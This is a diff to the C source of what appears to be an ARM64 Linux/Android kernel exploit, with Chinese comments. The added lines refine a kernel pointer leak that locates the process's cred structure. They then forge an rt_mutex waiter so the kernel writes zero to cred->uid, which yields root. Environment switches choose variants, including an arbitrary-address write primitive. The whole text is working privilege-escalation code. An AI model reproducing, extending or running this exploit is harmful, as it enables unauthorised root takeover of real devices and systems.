@@ -1395,6 +1395,8 @@ static uint64_t leak_cred(void)
             if (v & 0x3f) continue;
             if ((v & 0xfff) == 0) continue;
             if (v < 0xffffffc000000000ULL || v > 0xffffffc300000000ULL) continue;
+            /* ★A590: 滤掉 task 指针样本（mrs x8,sp_el0 那一路），剩下的才可能是 cred */
+            if (getenv("G12_CRED_NOTASK") && (v == (uint64_t)g_task || v == (uint64_t)g_cur)) continue;
             for (k2 = 0; k2 < hn; k2++) if (hv[k2] == v) break;
             if (k2 == hn) { if (hn >= 64) continue; hv[hn] = v; hc[hn] = 0; hn++; }
             hc[k2]++;
@@ -2754,7 +2756,17 @@ static void stamp_waiter(void)
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
                 : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
-            if (getenv("G12_HIJ_TGT_ABS")) {    /* ★A589: 任意目标/任意值（用于判页面可写性） */
+            if (getenv("G12_LEAFZERO_SCRATCH")) {   /* ★A590b: leaf-zero 但目标 = 自家喷涂页（无害诊断） */
+                *(uint64_t *)(buf + 0x80) = 0;
+                *(uint64_t *)(buf + 0x90) = _bufa + 0xE0UL;
+                { char _cb4[128]; snprintf(_cb4, sizeof _cb4, "leafzero-scratch tgt=%llx",
+                    (unsigned long long)(_bufa + 0xE0UL)); mark(_cb4); }
+            } else if (getenv("G12_LEAFZERO") && g_my_cred) {   /* ★A590: pc=0 + rb_left=cred+4 ⇒ 干净写 0 到 cred->uid */
+                *(uint64_t *)(buf + 0x80) = 0;                        /* waiter.pc = 0（leaf-zero） */
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_my_cred + 4ULL; /* rb_left = cred->uid */
+                { char _cb3[128]; snprintf(_cb3, sizeof _cb3, "leafzero cred=%llx tgt=%llx",
+                    (unsigned long long)g_my_cred, (unsigned long long)((uint64_t)g_my_cred + 4ULL)); mark(_cb3); }
+            } else if (getenv("G12_HIJ_TGT_ABS")) {    /* ★A589: 任意目标/任意值（用于判页面可写性） */
                 *(uint64_t *)(buf + 0x80) = (uint64_t)strtoull(getenv("G12_HIJ_VAL_ABS"), NULL, 0);
                 *(uint64_t *)(buf + 0x90) = (uint64_t)strtoull(getenv("G12_HIJ_TGT_ABS"), NULL, 0);
                 { char _cb2[128]; snprintf(_cb2, sizeof _cb2, "hij tgt=%s val=%s",
